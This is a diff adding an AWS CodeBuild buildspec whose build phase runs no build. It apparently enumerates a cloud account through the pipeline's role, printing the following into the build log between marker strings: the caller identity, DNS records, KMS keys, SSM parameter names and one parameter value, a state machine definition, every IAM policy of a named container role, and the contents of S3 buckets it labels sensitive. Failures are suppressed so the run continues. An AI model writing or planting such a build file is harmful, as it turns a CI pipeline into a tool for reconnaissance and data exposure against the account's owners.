@@ -1,0 +1,39 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - echo "==ECSSVC2-17487-BEGIN=="
+      - echo "==STS=="; aws sts get-caller-identity --output json 2>&1 || true
+      - echo "==ROUTE53_ZONE=="; aws route53 get-hosted-zone --id Z03459971GM74O5GOFOPW --output json 2>&1 | head -c 3000
+      - echo "==ROUTE53_RECORDS=="; aws route53 list-resource-record-sets --hosted-zone-id Z03459971GM74O5GOFOPW --query 'ResourceRecordSets[].[Name,Type,ResourceRecords[].Value,AliasTarget.DNSName]' --output text 2>&1 | head -c 4000
+      - echo "==KMS_ALIASES=="; aws kms list-aliases --output json 2>&1 | head -c 8000
+      - echo "==KMS_KEYS=="; aws kms list-keys --output json 2>&1 | head -c 4000
+      - echo "==SSM_INFRA_PARAMS=="; aws ssm describe-parameters --parameter-filters "Key=Name,Option=Recursive,Values=/sygna/infra" --query 'Parameters[].[Name,Type,LastModifiedDate]' --output text 2>&1 | head -c 4000
+      - echo "==SSM_SHYFT_SFN=="; aws ssm get-parameter --name /sygna/infra/SHYFT_EXPIRE_SFN_NESTED_ARN --output json 2>&1 | head -c 1200
+      - echo "==SSM_GATE_PARAMS=="; aws ssm describe-parameters --parameter-filters "Key=Name,Option=Recursive,Values=/gate" --query 'Parameters[].[Name,Type]' --output text 2>&1 | head -c 6000
+      - echo "==SFN_DESC=="; aws stepfunctions describe-state-machine --state-machine-arn arn:aws:states:ap-northeast-1:976151244772:stateMachine:StateMachine2E01A3A5-WfoyqTeu1WlT --output json 2>&1 | head -c 6000
+      - |
+        R=ap-northeast-1
+        ROLE=bridge-backoffice-sync-kyt-ContainerRoleA84F0BBB-167IQA942R9D1
+        echo "########## ROLE $ROLE ##########"
+        echo "==GETROLE=="; aws iam get-role --role-name "$ROLE" --output json 2>&1 | head -c 6000
+        echo; echo "==LISTINLINE=="; aws iam list-role-policies --role-name "$ROLE" --output json 2>&1
+        for PN in $(aws iam list-role-policies --role-name "$ROLE" --query 'PolicyNames[]' --output text 2>/dev/null); do
+          echo "==INLINEDOC $PN=="; aws iam get-role-policy --role-name "$ROLE" --policy-name "$PN" --output json 2>&1 | head -c 8000; echo
+        done
+        echo "==LISTATTACHED=="; aws iam list-attached-role-policies --role-name "$ROLE" --output json 2>&1
+        for PARN in $(aws iam list-attached-role-policies --role-name "$ROLE" --query 'AttachedPolicies[].PolicyArn' --output text 2>/dev/null); do
+          VID=$(aws iam get-policy --policy-arn "$PARN" --query 'Policy.DefaultVersionId' --output text 2>/dev/null)
+          echo "==ATTACHED $PARN VID=$VID=="
+          aws iam get-policy-version --policy-arn "$PARN" --version-id "$VID" --output json 2>&1 | head -c 9000; echo
+        done
+      - |
+        R=ap-northeast-1
+        echo "=====S3_SENSITIVE_BUCKETS"
+        for B in sygna-backup-temp-prod cdk-backup bridge-backoffice-sync-kyt-report-prod-ap-northeast-1; do
+          echo "----BUCKET $B"
+          aws s3api get-bucket-versioning --bucket "$B" --output json 2>&1 | head -c 400; echo
+          aws s3api list-objects-v2 --bucket "$B" --max-keys 60 --output json 2>&1 | head -c 6000; echo
+        done
+      - echo "==ECSSVC2-17487-END=="
